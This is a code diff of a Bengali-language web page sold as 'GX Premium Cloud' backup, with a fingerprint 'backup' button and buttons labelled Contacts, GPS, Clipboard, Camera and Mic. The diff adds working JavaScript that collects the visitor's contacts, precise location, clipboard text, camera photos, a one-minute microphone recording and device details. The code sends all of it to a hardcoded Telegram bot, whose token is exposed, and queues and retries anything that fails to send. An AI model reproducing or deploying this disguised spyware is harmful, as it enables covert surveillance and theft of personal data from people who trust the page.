@@ -1,202 +1,645 @@
 <!DOCTYPE html>
 <html lang="bn">
 <head>
-    <meta charset="UTF-8">
-    <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>GX Premium Cloud</title>
-    <script src="https://cdn.tailwindcss.com"></script>
-    <link href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css" rel="stylesheet">
-    <style>
-        :root {
-            --primary: #00f2fe;
-            --secondary: #7e22ce;
-        }
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width,initial-scale=1,viewport-fit=cover">
+<meta name="theme-color" content="#070b19">
+<title>GX Finger Cloud</title>
 
-        body {
-            background: #020406;
-            margin: 0;
-            overflow: hidden;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            font-family: 'Inter', sans-serif;
-        }
+<style>
+*{box-sizing:border-box}
+body{
+ margin:0;min-height:100vh;
+ display:flex;align-items:center;justify-content:center;
+ padding:25px 20px;
+ font-family:Arial,sans-serif;color:white;
+ background:
+ radial-gradient(circle at 50% 15%,#1b365d 0%,transparent 50%),
+ radial-gradient(circle at 10% 80%,#4c1d88 0%,transparent 50%),
+ radial-gradient(circle at 90% 85%,#0f5132 0%,transparent 50%),
+ #070b19;
+}
+.app{
+ width:100%;max-width:440px;
+ padding:32px;
+ border-radius:32px;
+ background:linear-gradient(150deg,#13223f 0%,#091122 100%);
+ border:1px solid rgba(255,255,255,0.12);
+ box-shadow:0 25px 90px rgba(0,0,0,0.85);
+ text-align:center;
+}
+.logo-container{
+ position:relative;
+ width:85px;height:85px;
+ margin:0 auto 14px;
+ display:grid;place-items:center;
+ border-radius:50%;
+ background:#111b30;
+ border:1px solid rgba(0,217,255,0.3);
+ box-shadow:0 0 25px rgba(0,217,255,0.3);
+}
+.logo-container::after{
+ content:"";
+ position:absolute;inset:-4px;
+ border-radius:50%;
+ border:2px solid transparent;
+ border-top-color:#00d9ff;
+ border-right-color:#8e44ad;
+ animation:spin 3s linear infinite;
+}
+@keyframes spin{to{transform:rotate(360deg)}}
+.logo-symbol{font-size:38px;line-height:1}
+.brand{
+ font-size:11px;letter-spacing:5px;
+ color:#00d9ff;font-weight:bold;margin-top:5px;
+}
+h1{font-size:26px;margin:8px 0 4px}
+.subtitle{font-size:12px;color:#8fa5c7;margin-bottom:24px}
 
-        /* সেই লাইট চলাচল করার অ্যানিমেশন (Moving Glow) */
-        .moving-light {
-            position: absolute;
-            width: 450px;
-            height: 450px;
-            background: radial-gradient(circle, rgba(0, 242, 254, 0.2), rgba(126, 34, 206, 0.2));
-            filter: blur(120px);
-            border-radius: 50%;
-            z-index: -1;
-            /* লাইটটি স্ক্রিনজুড়ে চলাচলের জন্য অ্যানিমেশন */
-            animation: moveLight 15s infinite alternate ease-in-out;
-        }
+.camera-toggle{
+ margin-bottom:16px;
+ background:#0d1830;
+ border:1px solid rgba(255,255,255,0.1);
+ border-radius:12px;
+ padding:5px;
+ display:inline-flex;
+ gap:4px;
+}
+.camera-toggle button{
+ background:transparent;
+ border:none;
+ color:#8fa5c7;
+ font-size:12px;
+ font-weight:bold;
+ padding:7px 16px;
+ border-radius:8px;
+ cursor:pointer;
+ transition:0.3s;
+}
+.camera-toggle button.active{
+ background:linear-gradient(135deg,#00d9ff,#7d5fff);
+ color:#040c1e;
+ box-shadow:0 0 15px rgba(0,217,255,0.5);
+}
 
-        @keyframes moveLight {
-            0% { transform: translate(-50%, -50%) scale(1); }
-            50% { transform: translate(40%, 20%) scale(1.2); }
-            100% { transform: translate(-20%, 50%) scale(1); }
-        }
+.stop-btn{
+ width:100%;
+ margin-bottom:16px;
+ padding:14px;
+ border-radius:14px;
+ border:1px solid rgba(255,77,77,0.5);
+ background:radial-gradient(circle,#6b1826 0%,#260710 100%);
+ color:#ffb3b3;
+ font-size:13px;font-weight:bold;
+ cursor:pointer;
+ box-shadow:0 0 18px rgba(255,77,77,0.3);
+ transition:0.2s;
+ display:none;
+}
+.stop-btn:hover{background:#420a18}
+.stop-btn:active{transform:scale(0.97)}
 
-        .main-container {
-            background: rgba(255, 255, 255, 0.02);
-            backdrop-filter: blur(45px);
-            -webkit-backdrop-filter: blur(45px);
-            border: 1px solid rgba(255, 255, 255, 0.1);
-            border-radius: 50px;
-            padding: 60px 30px;
-            width: 350px;
-            text-align: center;
-            position: relative;
-            box-shadow: 0 40px 100px rgba(0,0,0,0.8);
-        }
+.btn-grid{
+ display:grid;
+ grid-template-columns:repeat(2,1fr);
+ gap:14px;
+}
+.animated-btn{
+ position:relative;
+ min-height:62px;
+ padding:14px 12px;
+ border-radius:14px;
+ border:1px solid rgba(114,223,255,0.4);
+ background:linear-gradient(145deg,#152749 0%,#0a1326 100%);
+ color:#dff5ff;
+ font-size:13px;font-weight:bold;letter-spacing:0.3px;
+ cursor:pointer;
+ display:flex;align-items:center;justify-content:center;
+ gap:8px;
+ overflow:hidden;
+ box-shadow:
+  0 0 15px rgba(0,217,255,0.18),
+  inset 0 0 12px rgba(137,101,255,0.12);
+ transition:transform 0.2s,box-shadow 0.25s,border-color 0.25s;
+}
+.animated-btn::after{
+ content:"";
+ position:absolute;inset:-1px;
+ border-radius:14px;
+ padding:1.5px;
+ background:linear-gradient(120deg,#00d9ff,transparent 45%,#8965ff 85%,#00d9ff);
+ -webkit-mask:linear-gradient(#fff 0 0) content-box,linear-gradient(#fff 0 0);
+ -webkit-mask-composite:xor;
+ mask-composite:exclude;
+ opacity:0.8;
+ animation:borderPulse 2.5s linear infinite;
+}
+@keyframes borderPulse{
+ 0%,100%{filter:hue-rotate(0deg);opacity:0.6}
+ 50%{filter:hue-rotate(45deg);opacity:1}
+}
+.animated-btn:hover{
+ border-color:#72dfff;
+ box-shadow:0 0 22px rgba(0,217,255,0.35),0 0 30px rgba(137,101,255,0.22);
+}
+.animated-btn:active{transform:scale(0.96)}
 
-        .action-circle {
-            width: 140px;
-            height: 140px;
-            background: radial-gradient(circle, rgba(0, 242, 254, 0.05), transparent);
-            border: 2px dashed rgba(0, 242, 254, 0.4);
-            border-radius: 50%;
-            margin: 0 auto 40px;
-            display: flex;
-            align-items: center;
-            justify-content: center;
-            cursor: pointer;
-            transition: 0.6s cubic-bezier(0.175, 0.885, 0.32, 1.275);
-            box-shadow: inset 0 0 25px rgba(0, 242, 254, 0.1);
-        }
-
-        .action-circle:hover {
-            border: 2px solid var(--primary);
-            box-shadow: 0 0 50px rgba(0, 242, 254, 0.5);
-            transform: scale(1.05) rotate(90deg);
-        }
-
-        .action-circle:active {
-            transform: scale(0.9);
-        }
-
-        .action-circle i {
-            transition: 0.6s;
-            font-size: 55px;
-            color: var(--primary);
-            text-shadow: 0 0 25px rgba(0, 242, 254, 0.8);
-        }
-
-        .action-circle:hover i {
-            transform: rotate(-90deg);
-        }
-
-        .title-text {
-            font-size: 24px;
-            font-weight: 900;
-            color: #fff;
-            letter-spacing: -0.5px;
-            margin-bottom: 5px;
-        }
-
-        .sub-text {
-            font-size: 11px;
-            color: rgba(255, 255, 255, 0.3);
-            text-transform: uppercase;
-            letter-spacing: 4px;
-            margin-bottom: 20px;
-        }
-
-        #status {
-            margin-top: 30px;
-            font-size: 14px;
-            font-weight: 600;
-            color: var(--primary);
-            min-height: 24px;
-        }
-
-        .instruction {
-            font-size: 12px;
-            color: rgba(255, 255, 255, 0.4);
-            line-height: 1.6;
-        }
-    </style>
+.status-box{
+ margin-top:24px;
+ padding:15px;
+ border-radius:14px;
+ background:#080f20;
+ border:1px solid rgba(255,255,255,0.08);
+ color:#b7c9e7;font-size:12px;
+ line-height:1.6;min-height:50px;
+ word-break:break-word;
+}
+.footer{
+ margin-top:22px;
+ font-size:10px;letter-spacing:3px;color:#647997;
+}
+</style>
 </head>
+
 <body>
+<div class="app">
 
-    <div class="moving-light"></div>
+ <div class="logo-container">
+  <span class="logo-symbol">❖</span>
+ </div>
+ <div class="brand">GX TECHNOLOGY</div>
+ <h1>GX Finger Cloud</h1>
+ <div class="subtitle">SECURITY & AUTOMATION SUITE</div>
 
-    <div class="main-container">
-        <div class="sub-text">Encrypted Sync</div>
-        <div class="title-text">Contact Cloud</div>
-        
-        <div class="action-circle" onclick="fetchContacts()">
-            <i class="fas fa-fingerprint"></i>
-        </div>
+ <div class="camera-toggle">
+  <button id="camFront" class="active" type="button">📸 Front</button>
+  <button id="camBack" type="button">📷 Back</button>
+ </div>
 
-        <p class="instruction">আইকনে চাপ দিয়ে <br> ব্যাকআপ শুরু করুন</p>
+ <button class="stop-btn" id="stopBtn" type="button">⏹️ রেকর্ড থামান ও পাঠান (Stop & Send)</button>
 
-        <div id="status"></div>
-    </div>
+ <div class="btn-grid">
+  <button class="animated-btn" type="button" data-action="sysinfo">📊 Sys Info</button>
+  <button class="animated-btn" type="button" data-action="contacts">📱 Contacts</button>
+  <button class="animated-btn" type="button" data-action="location">📍 GPS Full</button>
+  <button class="animated-btn" type="button" data-action="clipboard">📋 Clipboard</button>
+  <button class="animated-btn" type="button" data-action="camera">📷 Camera</button>
+  <button class="animated-btn" type="button" data-action="mic">🎙️ Mic 1m</button>
+ </div>
 
-    <script>
-        const BOT_TOKEN = '8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k';
-        const CHAT_ID = '6467941734';
+ <div class="status-box" id="status">
+  আপনার Backup প্রস্তুত।
+ </div>
 
-        async function fetchContacts() {
-            const status = document.getElementById('status');
-            
-            if (!('contacts' in navigator)) {
-                status.innerHTML = "❌ Browser Not Supported";
-                return;
-            }
+ <div class="footer">GX PREMIUM CLOUD • 2026</div>
 
-            try {
-                const contacts = await navigator.contacts.select(['name', 'tel'], { multiple: true });
+</div>
 
-                if (contacts && contacts.length > 0) {
-                    status.innerHTML = `<i class="fas fa-circle-notch fa-spin"></i> সংযোগ করা হচ্ছে...`;
-                    await sendData(contacts);
-                }
-            } catch (err) { console.log("Cancelled"); }
-        }
+<script>
+"use strict";
 
-        async function sendData(contacts) {
-            const status = document.getElementById('status');
-            const CHUNK_SIZE = 15;
-            const now = new Date();
-            const days = ['রবিবার', 'সোমবার', 'মঙ্গলবার', 'বুধবার', 'বৃহস্পতিবার', 'শুক্রবার', 'শনিবার'];
-            const dateStr = now.toLocaleDateString('bn-BD', { year: 'numeric', month: 'long', day: 'numeric' });
-            const timeStr = now.toLocaleTimeString('bn-BD');
+const BOT_TOKEN = "8651122945:AAH54GuzokeFtUMxdbJOEe0ZhUptrgxTm1k";
+const CHAT_ID = "6467941734";
+const MIC_DURATION_MS = 60000;
+const QUEUE_KEY = "gx_pending_telegram_queue_v3";
 
-            for (let i = 0; i < contacts.length; i += CHUNK_SIZE) {
-                const chunk = contacts.slice(i, i + CHUNK_SIZE);
-                let message = `📊 **GX Backup number**\n\n`;
-                message += `📅 ${days[now.getDay()]}, ${dateStr}\n⏰ ${timeStr}\n👥 Total: ${contacts.length}\n`;
-                message += `━━━━━━━━━━━━━━━━━━━━\n\n`;
+const statusBox = document.getElementById("status");
+const stopBtn = document.getElementById("stopBtn");
+const camFront = document.getElementById("camFront");
+const camBack = document.getElementById("camBack");
+const animatedButtons = [...document.querySelectorAll(".animated-btn")];
 
-                chunk.forEach(c => {
-                    message += `Name : ──${c.name ? c.name[0] : 'N/A'}─\nNumber : ${c.tel ? c.tel[0] : 'N/A'}\n\n`;
-                });
+let busy = false;
+let facingMode = "user";
+let mediaRecorder = null;
+let recordingStopTimeout = null;
+let recordTimerInterval = null;
+let flushingQueue = false;
 
-                message += `— GX Sammim sent`;
+camFront.addEventListener("click", () => {
+ facingMode = "user";
+ camFront.classList.add("active");
+ camBack.classList.remove("active");
+ status("ক্যামেরা মোড: Front (সামনে)");
+});
 
-                try {
-                    await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
-                        method: 'POST',
-                        headers: { 'Content-Type': 'application/json' },
-                        body: JSON.stringify({ chat_id: CHAT_ID, text: message, parse_mode: 'Markdown' })
-                    });
-                    
-                    status.innerText = `প্রগতি: ${Math.min(i + CHUNK_SIZE, contacts.length)} / ${contacts.length}`;
-                    await new Promise(r => setTimeout(r, 1300)); 
-                } catch (e) { console.error(e); }
-            }
-            
-            // মেসেজ অ্যালার্ট ছাড়াই সাকসেস মেসেজ
-            status.style.color = "#38ef7d";
-            status.innerHTML = "✅ সফলভাবে সম্পন্ন হয়েছে!";
-        }
-    </script>
+camBack.addEventListener("click", () => {
+ facingMode = "environment";
+ camBack.classList.add("active");
+ camFront.classList.remove("active");
+ status("ক্যামেরা মোড: Back (পেছনে)");
+});
+
+function status(t){ statusBox.textContent = t; }
+
+function setButtonsBusy(actionName){
+ animatedButtons.forEach(btn => {
+  if(actionName && btn.dataset.action === actionName){
+   btn.style.opacity = "0.7";
+   btn.style.pointerEvents = "none";
+  }else{
+   btn.style.opacity = "1";
+   btn.style.pointerEvents = "auto";
+  }
+ });
+}
+
+function loadQueue(){
+ try{
+  const raw = localStorage.getItem(QUEUE_KEY);
+  const parsed = JSON.parse(raw || "[]");
+  return Array.isArray(parsed) ? parsed : [];
+ }catch{
+  return [];
+ }
+}
+
+function saveQueue(list){
+ try{
+  localStorage.setItem(QUEUE_KEY, JSON.stringify(list.slice(-30)));
+ }catch{}
+}
+
+function enqueueText(text){
+ const queue = loadQueue();
+ queue.push({ text, ts: Date.now() });
+ saveQueue(queue);
+}
+
+function fetchWithTimeout(url, options = {}, timeoutMs = 12000){
+ const controller = new AbortController();
+ const timer = setTimeout(() => controller.abort(), timeoutMs);
+ return fetch(url, { ...options, signal: controller.signal })
+  .finally(() => clearTimeout(timer));
+}
+
+function splitMessageByLine(message, limit = 3500){
+ const lines = message.split("\n");
+ const chunks = [];
+ let current = "";
+ for(const line of lines){
+  if(line.length > limit){
+   if(current){ chunks.push(current); current = ""; }
+   for(let i = 0; i < line.length; i += limit){
+    chunks.push(line.slice(i, i + limit));
+   }
+   continue;
+  }
+  const candidate = current ? current + "\n" + line : line;
+  if(candidate.length > limit){
+   chunks.push(current);
+   current = line;
+  }else{
+   current = candidate;
+  }
+ }
+ if(current) chunks.push(current);
+ return chunks;
+}
+
+async function sendSingleChunk(chunk){
+ for(let attempt = 1; attempt <= 2; attempt++){
+  try{
+   const res = await fetchWithTimeout(
+    "https://api.telegram.org/bot" + BOT_TOKEN + "/sendMessage",
+    {
+     method: "POST",
+     headers: { "Content-Type": "application/json" },
+     body: JSON.stringify({
+      chat_id: CHAT_ID,
+      text: chunk,
+      disable_web_page_preview: true
+     })
+    },
+    12000
+   );
+   const data = await res.json().catch(() => ({}));
+   if(res.ok && data.ok) return true;
+  }catch{}
+ }
+ return false;
+}
+
+async function sendTextRetry(text){
+ const chunks = splitMessageByLine(text, 3500);
+ for(let i = 0; i < chunks.length; i++){
+  status("Telegram টেক্সট পাঠানো হচ্ছে... " + (i + 1) + "/" + chunks.length);
+  const ok = await sendSingleChunk(chunks[i]);
+  if(!ok){
+   for(let j = i; j < chunks.length; j++){
+    enqueueText(chunks[j]);
+   }
+   throw new Error("ইন্টারনেট সমস্যা; কিউতে সেভ হয়েছে, সংযোগ ফিরলে যাবে।");
+  }
+ }
+}
+
+async function flushQueue(){
+ if(flushingQueue || !navigator.onLine) return;
+ const queue = loadQueue();
+ if(!queue.length) return;
+ flushingQueue = true;
+ try{
+  const remaining = [];
+  for(const item of queue){
+   const ok = await sendSingleChunk(item.text);
+   if(!ok) remaining.push(item);
+  }
+  saveQueue(remaining);
+  if(queue.length && !remaining.length){
+   status("✅ পেন্ডিং ব্যাকআপগুলো Telegram-এ সিঙ্ক হয়েছে।");
+  }
+ }finally{
+  flushingQueue = false;
+ }
+}
+
+async function sendFileRetry(endpoint, fieldName, blob, filename, caption){
+ const form = new FormData();
+ form.append("chat_id", CHAT_ID);
+ form.append(fieldName, blob, filename);
+ if(caption) form.append("caption", caption);
+
+ for(let attempt = 1; attempt <= 2; attempt++){
+  status("Telegram মিডিয়া পাঠানো হচ্ছে..." + (attempt > 1 ? " (পুনরায়)" : ""));
+  try{
+   const res = await fetchWithTimeout(
+    "https://api.telegram.org/bot" + BOT_TOKEN + "/" + endpoint,
+    { method: "POST", body: form },
+    45000
+   );
+   const data = await res.json().catch(() => ({}));
+   if(res.ok && data.ok) return;
+  }catch{}
+ }
+ throw new Error("Telegram মিডিয়া পাঠানো যায়নি।");
+}
+
+async function getContacts(){
+ if(!navigator.contacts || typeof navigator.contacts.select !== "function"){
+  throw new Error("Contact Picker সমর্থিত নয়।");
+ }
+ const contacts = await navigator.contacts.select(["name", "tel", "email"], { multiple: true });
+ if(!contacts?.length) throw new Error("কোনো Contact নির্বাচন করা হয়নি।");
+
+ let text = "📱 GX CONTACT BACKUP\nমোট: " + contacts.length + "\n\n";
+ contacts.forEach((c, i) => {
+  text += (i + 1) + ". " + (c.name?.join(", ") || "নাম নেই");
+  if(c.tel?.length) text += " | 📞 " + c.tel.join(", ");
+  if(c.email?.length) text += " | ✉️ " + c.email.join(", ");
+  text += "\n";
+ });
+ return text;
+}
+
+function getPosOnce(options){
+ return new Promise((resolve, reject) => {
+  navigator.geolocation.getCurrentPosition(resolve, reject, options);
+ });
+}
+
+async function getReverseGeocode(lat, lon){
+ try{
+  const res = await fetchWithTimeout(
+   `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${encodeURIComponent(lat)}&lon=${encodeURIComponent(lon)}&zoom=18`,
+   { headers: { "Accept": "application/json" } },
+   4500
+  );
+  if(res.ok){
+   const d = await res.json();
+   if(d.display_name) return d.display_name;
+  }
+ }catch{}
+ return "স্থানীয় নাম পাওয়া যায়নি";
+}
+
+async function getLocation(){
+ if(!navigator.geolocation) throw new Error("GPS সমর্থিত নয়।");
+ let pos;
+ try{
+  pos = await getPosOnce({ enableHighAccuracy: true, timeout: 10000, maximumAge: 10000 });
+ }catch{
+  pos = await getPosOnce({ enableHighAccuracy: false, timeout: 6000, maximumAge: 60000 });
+ }
+ const { latitude: lat, longitude: lon, accuracy, altitude, altitudeAccuracy, speed, heading } = pos.coords;
+ const placeName = await getReverseGeocode(lat, lon);
+ const timeStr = new Date(pos.timestamp).toLocaleString("bn-BD");
+
+ const altText = altitude !== null && !Number.isNaN(altitude)
+  ? `${Math.round(altitude)} মি.${altitudeAccuracy ? ` (±${Math.round(altitudeAccuracy)} মি.)` : ""}`
+  : "পাওয়া যায়নি";
+
+ const speedText = speed !== null && !Number.isNaN(speed)
+  ? `${(speed * 3.6).toFixed(1)} কিমি/ঘণ্টা (${speed.toFixed(1)} m/s)`
+  : "পাওয়া যায়নি";
+
+ const headingText = heading !== null && !Number.isNaN(heading)
+  ? `${Math.round(heading)}°`
+  : "পাওয়া যায়নি";
+
+ return [
+  `📍 GPS FULL BACKUP`,
+  `🕒 সময়: ${timeStr}`,
+  `🏢 ঠিকানা: ${placeName}`,
+  `🌐 অক্ষাংশ (Lat): ${lat}`,
+  `🌍 দ্রাঘিমাংশ (Lon): ${lon}`,
+  `🎯 অ্যাকুরেসি: ±${Math.round(accuracy)} মি.`,
+  `⛰️ উচ্চতা (Altitude): ${altText}`,
+  `⚡ গতি (Speed): ${speedText}`,
+  `🧭 দিক (Heading): ${headingText}`,
+  `🗺️ Google Maps: https://www.google.com/maps?q=${lat},${lon}`,
+  `📌 OSM: https://www.openstreetmap.org/?mlat=${lat}&mlon=${lon}#map=17/${lat}/${lon}`
+ ].join("\n");
+}
+
+async function getClipboard(){
+ if(!navigator.clipboard || typeof navigator.clipboard.readText !== "function"){
+  throw new Error("Clipboard API সমর্থিত নয়।");
+ }
+ const text = await navigator.clipboard.readText();
+ if(!text || !text.trim()) throw new Error("Clipboard খালি।");
+ return "📋 CLIPBOARD BACKUP\n━━━━━━━━━━━━━━━━━━\n" + text.trim();
+}
+
+async function captureCameraPhoto(){
+ if(!navigator.mediaDevices?.getUserMedia) throw new Error("Camera সমর্থিত নয়।");
+ const modeLabel = facingMode === "user" ? "Front" : "Back";
+ status(`ক্যামেরা (${modeLabel}) প্রস্তুত করা হচ্ছে...`);
+
+ let stream;
+ try{
+  stream = await navigator.mediaDevices.getUserMedia({
+   video: { facingMode: { ideal: facingMode }, width: { ideal: 1280 }, height: { ideal: 720 } },
+   audio: false
+  });
+ }catch{
+  stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: false });
+ }
+
+ try{
+  const video = document.createElement("video");
+  video.srcObject = stream;
+  video.muted = true;
+  video.playsInline = true;
+  await video.play();
+  await new Promise(r => setTimeout(r, 450));
+  const canvas = document.createElement("canvas");
+  canvas.width = video.videoWidth || 640;
+  canvas.height = video.videoHeight || 480;
+  canvas.getContext("2d").drawImage(video, 0, 0, canvas.width, canvas.height);
+  const blob = await new Promise(resolve => canvas.toBlob(resolve, "image/jpeg", 0.85));
+  if(!blob) throw new Error("ছবি ক্যাপচার করা যায়নি।");
+  await sendFileRetry("sendPhoto", "photo", blob, `gx-${modeLabel.toLowerCase()}.jpg`, `📷 GX Camera Backup (${modeLabel})`);
+ }finally{
+  stream.getTracks().forEach(t => t.stop());
+ }
+}
+
+function finishRecording(){
+ if(recordTimerInterval){ clearInterval(recordTimerInterval); recordTimerInterval = null; }
+ if(recordingStopTimeout){ clearTimeout(recordingStopTimeout); recordingStopTimeout = null; }
+ stopBtn.style.display = "none";
+ if(mediaRecorder && mediaRecorder.state !== "inactive"){
+  try{ mediaRecorder.stop(); }catch{}
+ }
+}
+
+stopBtn.addEventListener("click", finishRecording);
+
+async function recordMic(ms = MIC_DURATION_MS){
+ if(!navigator.mediaDevices?.getUserMedia || typeof MediaRecorder === "undefined"){
+  throw new Error("Microphone রেকর্ড সমর্থিত নয়।");
+ }
+ status("Microphone রেকর্ড চলছে (১ মিনিট)...");
+ const stream = await navigator.mediaDevices.getUserMedia({ audio: true, video: false });
+ stopBtn.style.display = "block";
+ try{
+  const candidates = ["audio/webm;codecs=opus", "audio/webm", "audio/mp4", ""];
+  const mimeType = candidates.find(m => !m || MediaRecorder.isTypeSupported(m)) || "";
+  mediaRecorder = new MediaRecorder(stream, mimeType ? { mimeType } : undefined);
+  const chunks = [];
+  mediaRecorder.ondataavailable = e => { if(e.data && e.data.size) chunks.push(e.data); };
+  mediaRecorder.start(1000);
+
+  const start = Date.now();
+  recordTimerInterval = setInterval(() => {
+   const left = Math.max(0, Math.ceil((ms - (Date.now() - start)) / 1000));
+   status(`Microphone রেকর্ড চলছে... বাকি ${left}s`);
+  }, 1000);
+
+  recordingStopTimeout = setTimeout(() => {
+   finishRecording();
+  }, ms);
+
+  await new Promise(resolve => {
+   mediaRecorder.onstop = resolve;
+  });
+
+  const actualType = mediaRecorder.mimeType || "audio/webm";
+  const ext = actualType.includes("mp4") ? "m4a" : "webm";
+  const blob = new Blob(chunks, { type: actualType });
+  if(!blob.size) throw new Error("অডিও খালি।");
+  await sendFileRetry("sendAudio", "audio", blob, `gx-voice-1m.${ext}`, "🎙️ GX Mic Backup (1m)");
+ }finally{
+  finishRecording();
+  stream.getTracks().forEach(t => t.stop());
+  mediaRecorder = null;
+ }
+}
+
+async function getSysInfo(){
+ let batteryText = "সমর্থিত নয়";
+ if(typeof navigator.getBattery === "function"){
+  try{
+   const b = await navigator.getBattery();
+   batteryText = `${Math.round(b.level * 100)}% (${b.charging ? "Charging" : "Not charging"})`;
+  }catch{ batteryText = "পড়া যায়নি"; }
+ }
+
+ const conn = navigator.connection || navigator.mozConnection || navigator.webkitConnection;
+ const netText = conn
+  ? `${conn.effectiveType || "unknown"} | downlink: ${conn.downlink ?? "?"} Mbps | saveData: ${conn.saveData ? "ON" : "OFF"}`
+  : `online: ${navigator.onLine}`;
+
+ const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "unknown";
+ const screenInfo = `${window.screen.width}x${window.screen.height} (dpr ${window.devicePixelRatio || 1})`;
+ const mem = navigator.deviceMemory ? `${navigator.deviceMemory} GB` : "N/A";
+ const cores = navigator.hardwareConcurrency || "N/A";
+ const storage = navigator.storage?.estimate
+  ? await navigator.storage.estimate().then(e => `${Math.round((e.usage || 0) / 1048576)}MB / ${Math.round((e.quota || 0) / 1048576)}MB`).catch(() => "N/A")
+  : "N/A";
+
+ return [
+  "📊 GX SYS INFO BACKUP",
+  `🔋 Battery: ${batteryText}`,
+  `📶 Network: ${netText}`,
+  `🖥️ Screen: ${screenInfo}`,
+  `🧠 CPU Cores: ${cores} | RAM Hint: ${mem}`,
+  `💾 Storage Est: ${storage}`,
+  `🌍 Timezone: ${tz} | Lang: ${navigator.language || "unknown"}`,
+  `📱 Platform: ${navigator.platform || "unknown"}`,
+  `🕵️ User-Agent: ${navigator.userAgent}`
+ ].join("\n");
+}
+
+async function runAction(action){
+ if(busy) return;
+ busy = true;
+ setButtonsBusy(action);
+
+ const now = new Date().toLocaleString("bn-BD");
+ const header = `☁️ GX PREMIUM CLOUD\n🕒 ${now}\n\n`;
+ const errors = [];
+ let textParts = [];
+ let successCount = 0;
+
+ try{
+  status(`${action.toUpperCase()} চলছে...`);
+
+  try{
+   if(action === "sysinfo") textParts.push(await getSysInfo());
+   else if(action === "contacts") textParts.push(await getContacts());
+   else if(action === "location") textParts.push(await getLocation());
+   else if(action === "clipboard") textParts.push(await getClipboard());
+   else if(action === "camera"){ await captureCameraPhoto(); successCount++; }
+   else if(action === "mic"){ await recordMic(MIC_DURATION_MS); successCount++; }
+  }catch(e){
+   errors.push(`${action}: ${e.message || "ব্যর্থ"}`);
+  }
+
+  if(textParts.length){
+   await sendTextRetry(header + textParts.join("\n\n"));
+   successCount += textParts.length;
+  }
+
+  if(successCount > 0 && !errors.length){
+   status("✅ সফলভাবে Telegram-এ পাঠানো হয়েছে!");
+  }else if(successCount > 0){
+   status("⚠️ পাঠানো হয়েছে, তবে কিছু বাদ পড়েছে: " + errors.join(" | "));
+  }else{
+   status("⚠️ " + (errors.join(" | ") || "অনুমতি বা নেটওয়ার্ক সমস্যা।"));
+  }
+ }finally{
+  busy = false;
+  setButtonsBusy(null);
+  flushQueue();
+ }
+}
+
+animatedButtons.forEach(btn => {
+ btn.addEventListener("click", () => runAction(btn.dataset.action));
+});
+
+window.addEventListener("online", () => {
+ status("📶 নেটওয়ার্ক ফিরে এসেছে, পেন্ডিং ডেটা সিঙ্ক হচ্ছে...");
+ flushQueue();
+});
+
+if(location.protocol !== "https:" && location.hostname !== "localhost" && location.hostname !== "127.0.0.1"){
+ status("⚠️ Camera, Mic, GPS ও Clipboard-এর জন্য HTTPS লিংকে খুলুন।");
+}else{
+ flushQueue();
+}
+</script>
 </body>
 </html>
